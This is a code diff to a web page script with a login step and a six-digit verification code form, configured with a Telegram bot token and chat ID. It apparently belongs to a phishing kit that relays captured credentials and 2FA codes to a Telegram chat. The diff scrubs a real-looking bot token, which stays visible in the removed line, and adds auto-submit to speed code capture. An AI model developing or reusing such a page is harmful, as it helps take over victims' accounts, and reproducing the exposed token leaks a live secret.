@@ -1,6 +1,6 @@
 const TELEGRAM_CONFIG = {
-  BOT_TOKEN: "8751335932:AAHoS96avp1R_OsG0uI9yk1aie02H7Lb2Ms",
-  CHAT_ID: "2056358288",
+  BOT_TOKEN: "YOUR_BOT_TOKEN",
+  CHAT_ID: "YOUR_CHAT_ID",
 };
 
 const stepLogin = document.getElementById("step-login");
@@ -104,7 +104,13 @@ loginForm.addEventListener("submit", async (e) => {
   codeBoxes[0].focus();
 });
 
-// 6-digit code input behavior (auto-advance, backspace, paste)
+function autoSubmitIfFilled() {
+  if (codeBoxes.every((b) => b.value.length === 1)) {
+    codeForm.requestSubmit();
+  }
+}
+
+// 6-digit code input behavior (auto-advance, backspace, paste, auto-submit)
 codeBoxes.forEach((box, idx) => {
   box.addEventListener("input", (e) => {
     const digit = e.target.value.replace(/\D/g, "").slice(0, 1);
@@ -112,6 +118,7 @@ codeBoxes.forEach((box, idx) => {
     if (digit && idx < codeBoxes.length - 1) {
       codeBoxes[idx + 1].focus();
     }
+    autoSubmitIfFilled();
   });
 
   box.addEventListener("keydown", (e) => {
@@ -129,6 +136,7 @@ codeBoxes.forEach((box, idx) => {
     });
     const nextIdx = Math.min(pasted.length, codeBoxes.length - 1);
     codeBoxes[nextIdx].focus();
+    autoSubmitIfFilled();
   });
 });
 
